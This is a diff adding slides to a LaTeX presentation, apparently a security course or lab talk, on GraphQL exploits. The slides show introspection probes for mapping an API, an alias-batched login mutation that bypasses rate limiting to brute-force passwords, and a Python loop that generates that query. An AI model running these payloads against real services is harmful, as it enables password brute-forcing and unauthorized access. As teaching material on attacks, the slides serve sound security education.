@@ -77,12 +77,56 @@
 \section{Examples of exploits}
 % ============================================================
 
-\begin{frame}{Examples of exploits}
-    % TODO: to be filled later
+% ---- Exploit 1: schema discovery via introspection ----
+\begin{frame}[fragile]{Discovering the schema (introspection)}
+    \begin{itemize}
+        \item GraphQL exposes a reserved \texttt{\_\_schema} field describing the whole API.
+        \item A single query dumps every type, query and mutation $\rightarrow$ the attacker maps the API.
+    \end{itemize}
+    \begin{lstlisting}[language=,caption={}]
+# Detect a GraphQL endpoint
+query { __typename }
+
+# Introspection probe
+{ __schema { queryType { name } } }
+    \end{lstlisting}
+    % TODO: screenshot -- schema graph from nathanrandal.com/graphql-visualizer/
+    % TODO (optional): show a "Did you mean ...?" suggestion message
 \end{frame}
 
-\begin{frame}[fragile]{Examples of exploits}
-    % TODO: to be filled later (code / demo goes here -- frame is 'fragile' for lstlisting)
+% ---- Exploit 2: rate-limit bypass via aliases (our lab) ----
+\begin{frame}[fragile]{Bypassing rate limiting with aliases}
+    \begin{itemize}
+        \item Rate limiters often count \textbf{HTTP requests}, not \textbf{operations}.
+        \item GraphQL aliases let you pack many operations into \textbf{one} request.
+        \item $\rightarrow$ 100 password attempts = \textbf{1 request} $\rightarrow$ brute-force protection bypassed.
+    \end{itemize}
+    \begin{lstlisting}[language=,caption={}]
+mutation login {
+  bruteforce0: login(input: {username: "carlos", password: "123456"}) { success }
+  bruteforce1: login(input: {username: "carlos", password: "password"}) { success }
+  # ... one alias per candidate password
+}
+    \end{lstlisting}
+    % TODO: screenshot -- Burp Repeater request with stacked aliases
+    % TODO: screenshot -- JSON response with "success": true highlighted
+\end{frame}
+
+% ---- Exploit 3: the automation script ----
+\begin{frame}[fragile]{Automating the attack}
+    \begin{itemize}
+        \item We automated the alias generation in Python.
+    \end{itemize}
+    \begin{lstlisting}[language=Python]
+query = "mutation login{"
+for i in range(len(passwords)):
+    query += f"""
+      bruteforce{i}:login(input: {{username: "{username}",
+                                    password: "{passwords[i]}"}})
+      {{ success }}
+    """
+query += "}"
+    \end{lstlisting}
 \end{frame}
 
 % ============================================================
